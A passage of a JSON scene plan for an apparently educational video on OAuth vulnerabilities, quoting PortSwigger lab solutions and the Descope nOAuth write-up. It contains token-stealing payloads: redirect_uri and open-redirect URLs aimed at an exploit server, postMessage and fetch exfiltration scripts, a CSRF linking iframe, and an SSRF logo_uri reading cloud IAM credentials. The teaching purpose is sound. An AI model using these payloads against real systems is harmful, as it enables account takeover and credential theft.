+      "This starts from the authorization request GET /auth?client_id=[...]",
+      "It then logs the user in by sending a POST request containing this information to its own /authenticate endpoint, along with the access token.",
+      "In Repeater, change the email address to carlos@carlos-montoya.net and send the request.",
+      "Right-click on the POST request and select Request in browser In original session",
+      "ACCESS THE LAB"
+     ]
+    }
+   ]
+  },
+  {
+   "part": 2,
+   "zone": "QUIZ CARD",
+   "name": "Quiz 1: Spotting cross-client token replay",
+   "metaphor": "A full-frame quiz card; the correct answer is the replay of a real token minted for a throwaway social app.",
+   "visual_identity": "quiz board (replay question)",
+   "elements": [
+    {
+     "id": "quiz",
+     "type": "QuizCard",
+     "slot": "full",
+     "data": {
+      "question": "A developer fixes that endpoint so the browser sends ONLY the OAuth access_token. The backend now calls the provider's /userinfo API itself, reads the verified email returned by the provider, and logs that user in—without checking which client_id (audience) the token was minted for. How can an attacker still hijack a victim's account?",
+      "options": [
+       "1) Impossible, because the email now comes directly from the provider over TLS",
+       "2) Register a separate attacker app (\"Daily Horoscope — Sign in with Social\"), get the victim to authorize it, and replay that valid access_token to the target app",
+       "3) Forge a random string as access_token so /userinfo defaults to admin"
+      ],
+      "answer": 1
+     },
+     "focus": [
+      {
+       "t": "question",
+       "when": "backend access token userinfo email client_id audience",
+       "act": "hold"
+      },
+      {
+       "t": "option.0",
+       "when": "impossible email provider tls",
+       "act": "reveal"
+      },
+      {
+       "t": "option.1",
+       "when": "attacker app daily horoscope authorize replay target app",
+       "act": "answer"
+      },
+      {
+       "t": "option.2",
+       "when": "forge random string userinfo admin",
+       "act": "reveal"
+      }
+     ]
+    }
+   ]
+  },
+  {
+   "part": 3,
+   "zone": "L/R SPLIT",
+   "name": "redirect_uri bypasses, Referer leaks, and fragment-preserving redirects",
+   "metaphor": "Three real lab cards stand over the request they describe: the full authorization URL, the bypass probes with their leaked artifacts, and the fragment/postMessage panel that carries the token out.",
+   "visual_identity": "three lab cards / full auth URL / bypass probes / fragment+postMessage",
+   "elements": [
+    {
+     "id": "lab",
+     "type": "ArticleCard",
+     "slot": "f00",
+     "data": {
+      "source": "PortSwigger",
+      "date": "PRACTITIONER",
+      "kicker": "WEB SECURITY ACADEMY",
+      "headline": "Lab: OAuth account hijacking via redirect_uri",
+      "body": [
+       "A misconfiguration by the OAuth provider makes it possible for an attacker to steal authorization codes associated with other users' accounts."
+      ]
+     },
+     "focus": [
+      {
+       "t": "masthead",
+       "when": "portswigger oauth account hijacking lab",
+       "act": "reveal"
+      },
+      {
+       "t": "date",
+       "when": "practitioner difficulty",
+       "act": "reveal"
+      },
+      {
+       "t": "kicker",
+       "when": "web security academy",
+       "act": "reveal"
+      },
+      {
+       "t": "headline",
+       "when": "account hijacking via redirect uri",
+       "act": "reveal"
+      },
+      {
+       "t": "body.0",
+       "when": "provider accepts any external redirect uri",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0,
+      0.32
+     ]
+    },
+    {
+     "id": "authurl",
+     "type": "CodePanel",
+     "slot": "f10",
+     "data": {
+      "title": "GET /auth",
+      "language": "http",
+      "lines": [
+       "GET /auth?client_id=YOUR-LAB-CLIENT-ID",
+       "  &redirect_uri=https://YOUR-LAB-ID.web-security-academy.net",
+       "  /oauth-callback/../post/next?path=",
+       "  https://exploit-server.net/exploit"
+      ],
+      "reveal": true
+     },
+     "focus": [
+      {
+       "t": "line.0",
+       "when": "get auth client id your lab client id",
+       "act": "reveal"
+      },
+      {
+       "t": "line.1",
+       "when": "redirect uri https your lab id web security academy net",
+       "act": "reveal"
+      },
+      {
+       "t": "line.2",
+       "when": "oauth callback post next path",
+       "act": "reveal"
+      },
+      {
+       "t": "line.3",
+       "when": "https exploit server net exploit",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0,
+      0.42
+     ]
+    },
+    {
+     "id": "open",
+     "type": "ArticleCard",
+     "slot": "f01",
+     "data": {
+      "source": "PortSwigger",
+      "date": "OAUTH AUTHENTICATION",
+      "kicker": "WEB SECURITY ACADEMY",
+      "headline": "Lab: Stealing OAuth access tokens via an open redirect",
+      "body": [
+       "Flawed validation by the OAuth service makes it possible for an attacker to leak access tokens to arbitrary pages on the client application."
+      ]
+     },
+     "focus": [
+      {
+       "t": "masthead",
+       "when": "stealing access tokens open redirect lab",
+       "act": "reveal"
+      },
+      {
+       "t": "date",
+       "when": "oauth authentication",
+       "act": "reveal"
+      },
+      {
+       "t": "kicker",
+       "when": "web security academy",
+       "act": "reveal"
+      },
+      {
+       "t": "headline",
+       "when": "open redirect lab",
+       "act": "reveal"
+      },
+      {
+       "t": "body.0",
+       "when": "flawed validation leak access tokens",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0.42,
+      0.78
+     ]
+    },
+    {
+     "id": "probes",
+     "type": "CodePanel",
+     "slot": "f11",
+     "data": {
+      "title": "bypass probes",
+      "language": "http",
+      "lines": [
+       "https://client.app.attacker.test  (prefix)",
+       "https://evil.client.app  (wildcard)",
+       "/oauth-callback/../post?postId=1  (traversal)",
+       "?code= leaked in Referer + history"
+      ],
+      "reveal": true
+     },
+     "focus": [
+      {
+       "t": "line.0",
+       "when": "https client app attacker test prefix",
+       "act": "reveal"
+      },
+      {
+       "t": "line.1",
+       "when": "https evil client app wildcard",
+       "act": "reveal"
+      },
+      {
+       "t": "line.2",
+       "when": "oauth callback post postid 1 traversal",
+       "act": "reveal"
+      },
+      {
+       "t": "line.3",
+       "when": "code leaked in referer history",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0.12,
+      0.55
+     ]
+    },
+    {
+     "id": "proxy",
+     "type": "ArticleCard",
+     "slot": "f02",
+     "data": {
+      "source": "PortSwigger",
+      "date": "EXPERT",
+      "kicker": "WEB SECURITY ACADEMY",
+      "headline": "Lab: Stealing OAuth access tokens via a proxy page",
+      "body": [
+       "identify a secondary vulnerability in the client application and use this as a proxy to steal an access token for the admin user's account"
+      ]
+     },
+     "focus": [
+      {
+       "t": "masthead",
+       "when": "proxy page lab stealing tokens",
+       "act": "reveal"
+      },
+      {
+       "t": "date",
+       "when": "expert difficulty",
+       "act": "reveal"
+      },
+      {
+       "t": "kicker",
+       "when": "web security academy",
+       "act": "reveal"
+      },
+      {
+       "t": "headline",
+       "when": "secondary vulnerability proxy",
+       "act": "reveal"
+      },
+      {
+       "t": "body.0",
+       "when": "admin user access token",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0.68,
+      1.0
+     ]
+    },
+    {
+     "id": "frag",
+     "type": "CodePanel",
+     "slot": "f12",
+     "data": {
+      "title": "fragment + postMessage",
+      "language": "js",
+      "lines": [
+       "HTTP/1.1 302 Found",
+       "Location: https://exploit-server.net/#access_token=eyJ...",
+       "window.location = '/?'+document.location.hash.substr(1)",
+       "parent.postMessage(location.href, '*')"
+      ],
+      "reveal": true
+     },
+     "focus": [
+      {
+       "t": "line.0",
+       "when": "http 1 1 302 found",
+       "act": "reveal"
+      },
+      {
+       "t": "line.1",
+       "when": "location https exploit server net access token eyj",
+       "act": "reveal"
+      },
+      {
+       "t": "line.2",
+       "when": "window location document location hash substr 1",
+       "act": "reveal"
+      },
+      {
+       "t": "line.3",
+       "when": "parent postmessage location href",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0.4,
+      0.92
+     ]
+    }
+   ],
+   "plan_sources": [
+    {
+     "id": "ps-redirect-uri",
+     "publisher": "PortSwigger Web Security Academy",
+     "title": "Lab: OAuth account hijacking via redirect_uri",
+     "author": "PortSwigger",
+     "date": "",
+     "url": "https://portswigger.net/web-security/oauth/lab-oauth-account-hijacking-via-redirect-uri",
+     "evidence": [
+      "Lab: OAuth account hijacking via redirect_uri",
+      "PRACTITIONER",
+      "A misconfiguration by the OAuth provider makes it possible for an attacker to steal authorization codes associated with other users' accounts.",
+      "you can submit any arbitrary value as the redirect_uri without encountering an error",
+      "Change the redirect_uri to point to the exploit server, then send the request and follow the redirect.",
+      "<iframe src=\"https://oauth-YOUR-LAB-OAUTH-SERVER-ID.oauth-server.net/auth?client_id=YOUR-LAB-CLIENT-ID&redirect_uri=https://YOUR-EXPLOIT-SERVER-ID.exploit-server.net&response_type=code&scope=openid%20profile%20email\"></iframe>",
+      "https://YOUR-LAB-ID.web-security-academy.net/oauth-callback?code=STOLEN-CODE",
+      "delete carlos to solve the lab"
+     ]
+    },
+    {
+     "id": "ps-open-redirect",
+     "publisher": "PortSwigger Web Security Academy",
+     "title": "Lab: Stealing OAuth access tokens via an open redirect",
+     "author": "PortSwigger",
+     "date": "",
+     "url": "https://portswigger.net/web-security/oauth/lab-oauth-stealing-oauth-access-tokens-via-an-open-redirect",
+     "evidence": [
+      "Lab: Stealing OAuth access tokens via an open redirect",
+      "OAUTH AUTHENTICATION",
+      "Flawed validation by the OAuth service makes it possible for an attacker to leak access tokens to arbitrary pages on the client application.",
+      "you can append additional characters to the default value without encountering an error, including the /../ path traversal sequence",
+      "https://YOUR-LAB-ID.web-security-academy.net/oauth-callback/../post?postId=1",
+      "https://oauth-YOUR-OAUTH-SERVER-ID.oauth-server.net/auth?client_id=YOUR-LAB-CLIENT-ID&redirect_uri=https://YOUR-LAB-ID.web-security-academy.net/oauth-callback/../post/next?path=https://YOUR-EXPLOIT-SERVER-ID.exploit-server.net/exploit&response_type=token&nonce=399721827&scope=openid%20profile%20email",
+      "Notice that this is an open redirect. You can even supply an absolute URL to elicit a redirect to a completely different domain",
+      "<script> window.location = '/?'+document.location.hash.substr(1) </script>",
+      "your access token is included in the URL as a fragment"
+     ]
+    },
+    {
+     "id": "ps-proxy-page",
+     "publisher": "PortSwigger Web Security Academy",
+     "title": "Lab: Stealing OAuth access tokens via a proxy page",
+     "author": "PortSwigger",
+     "date": "",
+     "url": "https://portswigger.net/web-security/oauth/lab-oauth-stealing-oauth-access-tokens-via-a-proxy-page",
+     "evidence": [
+      "Lab: Stealing OAuth access tokens via a proxy page",
+      "EXPERT",
+      "identify a secondary vulnerability in the client application and use this as a proxy to steal an access token for the admin user's account",
+      "the /post/comment/comment-form page uses the postMessage() method to send the window.location.href property to its parent window",
+      "it allows messages to be posted to any origin (*)",
+      "<script> window.addEventListener('message', function(e) { fetch(\"/\" + encodeURIComponent(e.data.data)) }, false) </script>",
+      "redirect_uri=https://YOUR-LAB-ID.web-security-academy.net/oauth-callback/../post/comment/comment-form&response_type=token&nonce=-1552239120&scope=openid%20profile%20email",
+      "the path is the full URL of the comment form, along with a fragment containing the access token"
+     ]
+    }
+   ]
+  },
+  {
+   "part": 3,
+   "zone": "L/R SPLIT",
+   "name": "Account takeover patterns: subdomain takeover, unverified email, and forced linking",
+   "metaphor": "Three columns carry the three patterns: the forced-linking lab card, the Descope quote, and the Azure claim table; under them the dangling CNAME allowlist, the state-less linking request and the iframe that binds the attacker's profile to the admin.",
+   "visual_identity": "lab card / descope quote / claim table / CNAME allowlist / linking request / iframe",
+   "elements": [
+    {
+     "id": "lab",
+     "type": "ArticleCard",
+     "slot": "f00",
+     "data": {
+      "source": "PortSwigger",
+      "date": "PRACTITIONER",
+      "kicker": "WEB SECURITY ACADEMY",
+      "headline": "Lab: Forced OAuth profile linking",
+      "body": [
+       "To solve the lab, use a CSRF attack to attach your own social media profile to the admin user's account on the blog website."
+      ]
+     },
+     "focus": [
+      {
+       "t": "masthead",
+       "when": "portswigger forced oauth profile linking",
+       "act": "reveal"
+      },
+      {
+       "t": "date",
+       "when": "practitioner difficulty",
+       "act": "reveal"
+      },
+      {
+       "t": "kicker",
+       "when": "web security academy",
+       "act": "reveal"
+      },
+      {
+       "t": "headline",
+       "when": "forced oauth profile linking lab",
+       "act": "reveal"
+      },
+      {
+       "t": "body.0",
+       "when": "csrf attack attach social media profile",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0.5,
+      0.86
+     ]
+    },
+    {
+     "id": "quote",
+     "type": "QuoteBanner",
+     "slot": "f01",
+     "data": {
+      "kicker": "nOAuth",
+      "quote": "In Microsoft Azure AD, the email claim is both mutable and unverified so it should never be trusted or used as an identifier.",
+      "attribution": "Omer Cohen · Descope, 20 June 2023"
+     },
+     "focus": [
+      {
+       "t": "quote",
+       "when": "trusting email claim without verifying ownership",
+       "act": "reveal"
+      },
+      {
+       "t": "attribution",
+       "when": "unverified email provider lets users set",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0.18,
+      0.56
+     ]
+    },
+    {
+     "id": "claim",
+     "type": "FieldTable",
+     "slot": "f02",
+     "data": {
+      "title": "azure claim",
+      "rows": [
+       {
+        "key": "sub",
+        "value": "00000000-0000-0000-0000-000000000000",
+        "note": "attacker object id"
+       },
+       {
+        "key": "email",
+        "value": "omer@descope.com",
+        "note": "mutable, unverified"
+       },
+       {
+        "key": "tenant",
+        "value": "l33th4x0r.onmicrosoft.com",
+        "note": "attacker-controlled tenant"
+       },
+       {
+        "key": "iss",
+        "value": "https://sts.windows.net/",
+        "note": "issuer, not the identifier"
+       },
+       {
+        "key": "merge",
+        "value": "find user by email -> victim session",
+        "note": "auto-merge by email"
+       }
+      ],
+      "reveal": true
+     },
+     "focus": [
+      {
+       "t": "title",
+       "when": "second trusting the email claim",
+       "act": "reveal"
+      },
+      {
+       "t": "row.0",
+       "when": "attacker object id sub claim",
+       "act": "reveal"
+      },
+      {
+       "t": "row.1",
+       "when": "omer at descope mutable unverified",
+       "act": "reveal"
+      },
+      {
+       "t": "row.2",
+       "when": "attacker tenant l33th4x0r",
+       "act": "reveal"
+      },
+      {
+       "t": "row.3",
+       "when": "issuer not the identifier",
+       "act": "reveal"
+      },
+      {
+       "t": "row.4",
+       "when": "auto merges logins by email",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0.2,
+      0.62
+     ]
+    },
+    {
+     "id": "dns",
+     "type": "CodePanel",
+     "slot": "f10",
+     "data": {
+      "title": "redirect_uri allowlist",
+      "language": "dns",
+      "lines": [
+       "*.company.com  # wildcard",
+       "CNAME old-promo.company.com",
+       "  -> unclaimed cloud app",
+       "GET /oauth-callback?code=..."
+      ],
+      "reveal": true
+     },
+     "focus": [
+      {
+       "t": "line.0",
+       "when": "company com wildcard",
+       "act": "reveal"
+      },
+      {
+       "t": "line.1",
+       "when": "cname old promo company com",
+       "act": "reveal"
+      },
+      {
+       "t": "line.2",
+       "when": "unclaimed cloud app",
+       "act": "reveal"
+      },
+      {
+       "t": "line.3",
+       "when": "get oauth callback code",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0,
+      0.42
+     ]
+    },
+    {
+     "id": "link",
+     "type": "CodePanel",
+     "slot": "f11",
+     "data": {
+      "title": "GET /oauth-linking",
+      "language": "http",
+      "lines": [
+       "GET /oauth-linking?code=attacker_code",
+       "state: (missing)",
+       "Cookie: ***",
+       "drop the request -> code stays valid"
+      ],
+      "reveal": true
+     },
+     "focus": [
+      {
+       "t": "line.0",
+       "when": "get oauth linking code attacker code",
+       "act": "reveal"
+      },
+      {
+       "t": "line.1",
+       "when": "state missing",
+       "act": "reveal"
+      },
+      {
+       "t": "line.2",
+       "when": "cookie",
+       "act": "reveal"
+      },
+      {
+       "t": "line.3",
+       "when": "drop the request code stays valid",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0.52,
+      0.88
+     ]
+    },
+    {
+     "id": "iframe",
+     "type": "CodePanel",
+     "slot": "f12",
+     "data": {
+      "title": "iframe delivery",
+      "language": "html",
+      "lines": [
+       "<iframe src=\"/oauth-linking?code=attacker_code\">",
+       "admin profile -> attacker social login",
+       "Signed in as: admin",
+       "LAB SOLVED"
+      ],
+      "reveal": true
+     },
+     "focus": [
+      {
+       "t": "line.0",
+       "when": "iframe src oauth linking code attacker code",
+       "act": "reveal"
+      },
+      {
+       "t": "line.1",
+       "when": "admin profile attacker social login",
+       "act": "reveal"
+      },
+      {
+       "t": "line.2",
+       "when": "signed in as admin",
+       "act": "reveal"
+      },
+      {
+       "t": "line.3",
+       "when": "lab solved",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0.66,
+      1.0
+     ]
+    }
+   ],
+   "plan_sources": [
+    {
+     "id": "ps-forced-linking",
+     "publisher": "PortSwigger Web Security Academy",
+     "title": "Lab: Forced OAuth profile linking",
+     "author": "PortSwigger",
+     "date": "",
+     "url": "https://portswigger.net/web-security/oauth/lab-oauth-forced-oauth-profile-linking",
+     "evidence": [
+      "Lab: Forced OAuth profile linking",
+      "PRACTITIONER",
+      "use a CSRF attack to attach your own social media profile to the admin user's account on the blog website",
+      "This lab gives you the option to attach a social media profile to your account so that you can log in via OAuth instead of using the normal username and password.",
+      "the redirect_uri for this functionality sends the authorization code to /oauth-linking",
+      "notice that the request does not include a state parameter to protect against CSRF attacks",
+      "Go to Burp Proxy and forward any requests until you have intercepted the one for GET /oauth-linking?code=[...]",
+      "Drop the request. This is important to ensure that the code is not used and, therefore, remains valid.",
+      "create an iframe in which the src attribute points to the URL you just copied",
+      "it will complete the OAuth flow using your social media profile, attaching it to the admin account on the blog website"
+     ]
+    },
+    {
+     "id": "descope-noauth",
+     "publisher": "Descope",
+     "title": "nOAuth: How Microsoft OAuth Misconfiguration Can Lead to Full Account Takeover",
+     "author": "Omer Cohen",
+     "date": "2023-06-20",
+     "url": "https://www.descope.com/blog/post/noauth",
+     "evidence": [
+      "nOAuth: How Microsoft OAuth Misconfiguration Can Lead to Full Account Takeover",
+      "Company Updates",
+      "June 20, 2023",
+      "20 June 2023",
+      "Omer Cohen, Chief Security Officer",
+      "According to the OAuth specification, the user is uniquely identified by the sub (subject) claim.",
+      "In Microsoft Azure AD, the email claim is both mutable and unverified so it should never be trusted or used as an identifier.",
+      "A bad actor can change the Email attribute under Contact Information in the Azure AD account to control the email claim in the returned identity JWT.",
+      "Victim's email address: omer@descope[.]com",
+      "Attacker's email address: badguy@l33th4x0r.onmicrosoft.com",
+      "in the case of nOAuth, as the email address is not trusted or verified, merging user accounts results in full account takeover by the attacker",
+      "nOAuth is an authentication implementation flaw that can affect Microsoft Azure AD multi-tenant OAuth applications."
+     ]
+    }
+   ]
+  },
+  {
+   "part": 3,
+   "zone": "LOWER THIRD",
+   "name": "Provider-side surface: SSRF via OpenID dynamic client registration",
+   "metaphor": "The lab card and discovery document sit above the registration request that plants the internal logo_uri, the /client/logo fetch that triggers it, and the metadata response carrying the IAM keys back out as the client logo.",
+   "visual_identity": "lab card / discovery browser / register body / logo_uri / logo fetch / metadata",
+   "elements": [
+    {
+     "id": "lab",
+     "type": "ArticleCard",
+     "slot": "e00",
+     "data": {
+      "source": "PortSwigger",
+      "date": "OAUTH AUTHENTICATION",
+      "kicker": "WEB SECURITY ACADEMY",
+      "headline": "Lab: SSRF via OpenID dynamic client registration",
+      "body": [
+       "Some client-specific data is used in an unsafe way by the OAuth service, which exposes a potential vector for SSRF."
+      ]
+     },
+     "focus": [
+      {
+       "t": "masthead",
+       "when": "portswigger sixth lab ssrf",
+       "act": "reveal"
+      },
+      {
+       "t": "date",
+       "when": "oauth authentication lab",
+       "act": "reveal"
+      },
+      {
+       "t": "kicker",
+       "when": "web security academy",
+       "act": "reveal"
+      },
+      {
+       "t": "headline",
+       "when": "ssrf via openid dynamic client registration",
+       "act": "reveal"
+      },
+      {
+       "t": "body.0",
+       "when": "client-specific data unsafe oauth service",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0,
+      0.4
+     ]
+    },
+    {
+     "id": "reg",
+     "type": "CodePanel",
+     "slot": "e01",
+     "data": {
+      "title": "POST /reg",
+      "language": "http",
+      "lines": [
+       "POST /reg HTTP/1.1",
+       "Content-Type: application/json",
+       "\"redirect_uris\": [\"https://example.com\"]"
+      ],
+      "reveal": true
+     },
+     "focus": [
+      {
+       "t": "line.0",
+       "when": "post reg http 1 1",
+       "act": "reveal"
+      },
+      {
+       "t": "line.1",
+       "when": "content type application json",
+       "act": "reveal"
+      },
+      {
+       "t": "line.2",
+       "when": "redirect uris https example com",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0.22,
+      0.6
+     ]
+    },
+    {
+     "id": "logo",
+     "type": "CodePanel",
+     "slot": "e02",
+     "data": {
+      "title": "logo_uri",
+      "language": "json",
+      "lines": [
+       "\"logo_uri\": \"http://169.254.169.254/latest/meta-data/iam/",
+       "  security-credentials/admin/\"",
+       "-> GET /client/CLIENT-ID/logo"
+      ],
+      "reveal": true
+     },
+     "focus": [
+      {
+       "t": "line.0",
+       "when": "logo uri http 169 254 169 254 latest meta data iam",
+       "act": "reveal"
+      },
+      {
+       "t": "line.1",
+       "when": "security credentials admin",
+       "act": "reveal"
+      },
+      {
+       "t": "line.2",
+       "when": "get client client id logo",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0.36,
+      0.74
+     ]
+    },
+    {
+     "id": "config",
+     "type": "BrowserScreen",
+     "slot": "e03",
+     "data": {
+      "url": "https://oauth-YOUR-OAUTH-SERVER.oauth-server.net/.well-known/openid-configuration",
+      "pageTitle": "openid-configuration",
+      "page": [
+       "\"issuer\": \"https://oauth-...oauth-server.net\",",
+       "\"registration_endpoint\": \".../reg\""
+      ],
+      "pageTag": null
+     },
+     "focus": [
+      {
+       "t": "url",
+       "when": "well-known slash openid-configuration",
+       "act": "reveal"
+      },
+      {
+       "t": "page.0",
+       "when": "issuer oauth server",
+       "act": "reveal"
+      },
+      {
+       "t": "page.1",
+       "when": "slash reg endpoint",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0.1,
+      0.45
+     ]
+    },
+    {
+     "id": "fetch",
+     "type": "CodePanel",
+     "slot": "e04",
+     "data": {
+      "title": "GET /client/CLIENT-ID/logo",
+      "language": "http",
+      "lines": [
+       "GET /client/CLIENT-ID/logo",
+       "200 OK",
+       "GET /latest/meta-data/iam/security-credentials/admin/"
+      ],
+      "reveal": true
+     },
+     "focus": [
+      {
+       "t": "line.0",
+       "when": "get client client id logo",
+       "act": "reveal"
+      },
+      {
+       "t": "line.1",
+       "when": "200 ok",
+       "act": "reveal"
+      },
+      {
+       "t": "line.2",
+       "when": "get latest meta data iam security credentials admin",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0.5,
+      0.86
+     ]
+    },
+    {
+     "id": "meta",
+     "type": "CodePanel",
+     "slot": "e05",
+     "data": {
+      "title": "metadata",
+      "language": "json",
+      "lines": [
+       "\"AccessKeyId\": \"ASIA...\",",
+       "\"SecretAccessKey\": \"***\",",
+       "\"Token\": \"***\""
+      ],
+      "reveal": true
+     },
+     "focus": [
+      {
+       "t": "line.0",
+       "when": "accesskeyid asia",
+       "act": "reveal"
+      },
+      {
+       "t": "line.1",
+       "when": "secretaccesskey",
+       "act": "reveal"
+      },
+      {
+       "t": "line.2",
+       "when": "token",
+       "act": "reveal"
+      }
+     ],
+     "phase": [
+      0.66,
+      1.0
+     ]
+    }
+   ],
+   "plan_sources": [
+    {
+     "id": "ps-registration-ssrf",
+     "publisher": "PortSwigger Web Security Academy",
+     "title": "Lab: SSRF via OpenID dynamic client registration",
+     "author": "PortSwigger",
+     "date": "",
+     "url": "https://portswigger.net/web-security/oauth/openid/lab-oauth-ssrf-via-openid-dynamic-client-registration",
+     "evidence": [
+      "Lab: SSRF via OpenID dynamic client registration",
+      "OAUTH AUTHENTICATION",
+      "Some client-specific data is used in an unsafe way by the OAuth service, which exposes a potential vector for SSRF.",
+      "Notice that the client registration endpoint is located at /reg",
+      "POST /reg HTTP/1.1",
+      "Content-Type: application/json",
+      "\"redirect_uris\" : [ \"https://example.com\" ]",
+      "the Authorize page displays the client application's logo. This is fetched from /client/CLIENT-ID/logo",
+      "client applications can provide the URL for their logo using the logo_uri property during dynamic registration",
+      "\"logo_uri\" : \"http://169.254.169.254/latest/meta-data/iam/security-credentials/admin/\"",
+      "the response contains the sensitive metadata for the OAuth provider's cloud environment, including the secret access key",
+      "Observe that the response contains various metadata associated with your new client application, including a new client_id"
+     ]
+    }
+   ]
+  },
+  {
+   "part": 4,
+   "zone": "L/R SPLIT",
+   "name": "Systematic detection across The OAuth Dance",
+   "metaphor": "An inspector's route: four probe cards on the left, and a magnifier that walks a physical pipeline on the right, opening four checkpoints in order.",
+   "visual_identity": "inspection route / magnifier probe / four checkpoints",
+   "elements": [
+    {
+     "id": "route",
+     "type": "MetaphorScene",
+     "slot": "full",
+     "data": {
+      "layout": "route",
+      "actors": [
+       {
+        "id": "p1",
+        "kind": "card",
+        "x": -430,
+        "y": -220,
+        "w": 760,
+        "h": 118,
+        "title": "1. Inspect /auth & /.well-known",
+        "lines": [
+         "response_type, state entropy,",
+         "PKCE code_challenge, /reg"
+        ],
+        "tone": "mint"
+       },
+       {
+        "id": "p2",
+        "kind": "card",
+        "x": -430,
+        "y": -85,
+        "w": 760,
+        "h": 118,
+        "title": "2. Probe redirect_uri Parser",
+        "lines": [
+         "external host, subdomain suffix,",
+         "/../ traversal -> open redirect or postMessage"
+        ],
+        "tone": "amber"
+       },
+       {
+        "id": "p3",
+        "kind": "card",
+        "x": -430,
+        "y": 50,
+        "w": 760,
+        "h": 118,
+        "title": "3. Audit Callback & Token Binding",
+        "lines": [
+         "drop/replay state, Referer leaks,",
+         "POST /authenticate tampering, cross-app token replay"
+        ],
+        "tone": "coral"
+       },
+       {
+        "id": "p4",
+        "kind": "card",
+        "x": -430,
+        "y": 185,
+        "w": 760,
+        "h": 118,
+        "title": "4. Test Account-Merge Rules",
+        "lines": [
+         "unverified email collision",
+         "& profile-linking CSRF"
+        ],
+        "tone": "coral"
+       },
+       {
+        "id": "k1",
+        "kind": "node",
+        "x": 470,
+        "y": -190,
+        "w": 300,
+        "h": 74,
+        "label": "response_type",
+        "sub": "state entropy",
+        "tone": "mint"
+       },
+       {
+        "id": "k2",
+        "kind": "node",
+        "x": 470,
+        "y": -60,
+        "w": 300,
+        "h": 74,
+        "label": "redirect_uri Parser",
+        "sub": "external host",
+        "tone": "amber"
+       },
+       {
+        "id": "k3",
+        "kind": "node",
+        "x": 470,
+        "y": 70,
+        "w": 300,
+        "h": 74,
+        "label": "POST /authenticate tampering",
+        "sub": "Referer leaks",
+        "tone": "coral"
+       },
+       {
+        "id": "k4",
+        "kind": "node",
+        "x": 470,
+        "y": 200,
+        "w": 300,
+        "h": 74,
+        "label": "unverified email collision",
+        "sub": "profile-linking CSRF",
+        "tone": "coral"
+       },
+       {
+        "id": "probe",
+        "kind": "probe",
+        "x": 700,
+        "y": -265,
+        "w": 220,
+        "h": 52,
+        "label": "",
+        "tone": "mint"
+       }
+      ],
+      "links": [
+       {
+        "from": "k1",
+        "to": "k2",
+        "tone": "muted"
+       },
+       {
+        "from": "k2",
+        "to": "k3",
+        "tone": "muted"
+       },
+       {
+        "from": "k3",
+        "to": "k4",
+        "tone": "muted"
+       }
+      ]
+     },
+     "focus": [
+      {
+       "t": "actor.p1",
+       "when": "audit integrations four passes first inspect auth well-known response type state entropy pkce reg",
+       "act": "slide"
+      },
+      {
+       "t": "actor.k1",
+       "when": "inspect auth endpoint",
+       "act": "travel"
+      },
+      {
+       "t": "actor.p2",
+       "when": "second test redirect uri external host subdomain traversal",
+       "act": "slide"
+      },
+      {
+       "t": "actor.k2",
+       "when": "redirect parser probe",
+       "act": "travel"
+      },
+      {
+       "t": "actor.p3",
+       "when": "third callback state referer authenticate tampering replay",
+       "act": "slide"
+      },
+      {
+       "t": "actor.k3",
+       "when": "callback token binding audit",
+       "act": "travel"
+      },
+      {
+       "t": "actor.p4",
+       "when": "fourth unverified email collision profile linking csrf",
+       "act": "slide"
+      },
+      {
+       "t": "actor.k4",
+       "when": "merge rules test accounts",
+       "act": "travel"
+      }
+     ]
+    }
+   ]
+  },
+  {
+   "part": 4,
+   "zone": "FULL",
+   "name": "OAuth verification checklist",
+   "metaphor": "A sign-off board: four evidence rows clipped to the board, each punched with a check stamp as the narration clears it.",
+   "visual_identity": "sign-off board / four clipped rows / punch stamps",
+   "elements": [
+    {
+     "id": "board",
+     "type": "MetaphorScene",
+     "slot": "full",
+     "data": {
+      "layout": "signoff",
+      "actors": [
+       {
+        "id": "title",
+        "kind": "tag",
+        "x": 0,
+        "y": -278,
+        "w": 760,
+        "h": 48,
+        "label": "OAuth Verification Checklist",
+        "tone": "mint"
+       },
+       {
+        "id": "r1",
+        "kind": "check",
+        "x": 0,
+        "y": -195,
+        "w": 1500,
+        "h": 98,
+        "label": "1. Record a baseline login across two owned test accounts before testing cross-account swaps",
+        "state": "todo",
+        "tone": "mint"
+       },
+       {
+        "id": "r2",
+        "kind": "check",
+        "x": 0,
+        "y": -75,
+        "w": 1500,
+        "h": 98,
+        "label": "2. Point redirect_uri, open-redirect, and subdomain probes strictly at controlled listeners",
+        "state": "todo",
+        "tone": "mint"
+       },
+       {
+        "id": "r3",
+        "kind": "check",
+        "x": 0,
+        "y": 45,
+        "w": 1500,
+        "h": 98,
+        "label": "3. Confirm server-side aud, iss, and email_verified checks rather than assuming /userinfo is enough",
+        "state": "todo",
+        "tone": "mint"
+       },
+       {
+        "id": "r4",
+        "kind": "check",
+        "x": 0,
+        "y": 165,
+        "w": 1500,
+        "h": 98,
+        "label": "4. Prove missing-state CSRF or account merging inside an isolated browser profile, never against real users",
+        "state": "todo",
+        "tone": "mint"
+       }
+      ],
+      "links": []
+     },
+     "focus": [
+      {
+       "t": "actor.title",
+       "when": "verification checklist four checks report",
+       "act": "pulse"
+      },
+      {
+       "t": "actor.r1",
+       "when": "one baseline login two owned test accounts swaps",
+       "act": "check"
+      },
+      {
+       "t": "actor.r2",
+       "when": "two redirect uri open redirect subdomain controlled listeners",
+       "act": "check"
+      },
+      {
+       "t": "actor.r3",
+       "when": "three audience issuer email verified userinfo",
+       "act": "check"
+      },
+      {
+       "t": "actor.r4",
+       "when": "four missing state csrf merge isolated profiles",
+       "act": "check"
+      }
+     ]
+    }
+   ]
+  },
+  {
+   "part": 5,
